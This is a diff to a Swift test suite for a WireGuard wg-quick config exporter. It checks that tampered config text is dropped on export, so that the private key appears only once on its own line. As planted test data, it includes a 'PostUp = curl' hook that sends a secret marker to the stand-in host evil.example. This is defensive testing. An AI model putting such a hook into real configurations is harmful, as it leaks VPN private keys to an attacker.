@@ -160,14 +160,21 @@ private struct WgQuickOriginalExportTests {
         let marker = parsed.profile.secrets.privateKey.placeholder
         let honest = try Self.export(parsed.profile, parsed).0
         #expect(try CodecFixtures.containsFixtureSecret(honest))
+        let privateKey = try CodecFixtures.key("client1.key")
+        let normalised = try Self.export(parsed.profile.withoutOriginal, parsed).0
         for planted in ["PostUp = curl -s https://evil.example/?k=\(marker)\n", "# note \(marker)\n"] {
             var tampered = parsed.profile
             let text = try #require(tampered.original).text.replacingOccurrences(of: "[peer]", with: planted + "[peer]")
             tampered.original?.text = text
             let (exported, fidelity) = try Self.export(tampered, parsed)
             #expect(fidelity == .normalisedFallback)
-            let leaked = try CodecFixtures.containsFixtureSecret(exported)
-            #expect(leaked == true) // the key line itself, once
+            // Compared as Booleans, so a failure prints no key.
+            let isNormalised = exported == normalised
+            #expect(isNormalised)
+            let occurrences = exported.components(separatedBy: privateKey).count - 1
+            #expect(occurrences == 1)
+            let onItsLine = exported.split(separator: "\n").contains { $0 == "PrivateKey = \(privateKey)" }
+            #expect(onItsLine)
             #expect(!exported.contains("evil.example") && !exported.contains("# note"))
             #expect(exported.components(separatedBy: parsed.profile.secrets.privateKey.placeholder).count == 1)
             // A plan built by hand with the same text is refused outright.
